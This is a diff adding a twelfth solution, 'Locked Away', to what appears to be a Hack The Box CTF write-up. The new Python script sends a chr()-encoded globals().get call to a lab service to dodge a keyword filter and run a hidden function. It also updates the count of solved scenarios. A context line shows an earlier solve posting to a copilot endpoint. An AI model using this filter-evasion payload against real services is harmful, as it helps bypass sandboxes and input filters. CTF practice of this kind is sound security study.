@@ -166,6 +166,18 @@ r = s.post("<base>/api/copilot/complete_and_run",
 print(re.search(r"HTB\{[^}]+\}", r.text).group(0))
 ```
 
+## 12. Locked Away
+
+```python
+# Send this single line to the service:
+# globals().get(chr(111)+chr(112)+chr(101)+chr(110)+chr(95)+chr(99)+chr(104)+chr(101)+chr(115)+chr(116))()
+import socket
+s = socket.create_connection(("<ip>", <port>), timeout=10)
+payload = "globals().get(" + "+".join(f"chr({ord(c)})" for c in "open_chest") + ")()"
+s.sendall((payload + "\n").encode())
+print(s.recv(4096).decode(errors="replace"))
+```
+
 ## Verification
 
-All eleven scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
+All twelve scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
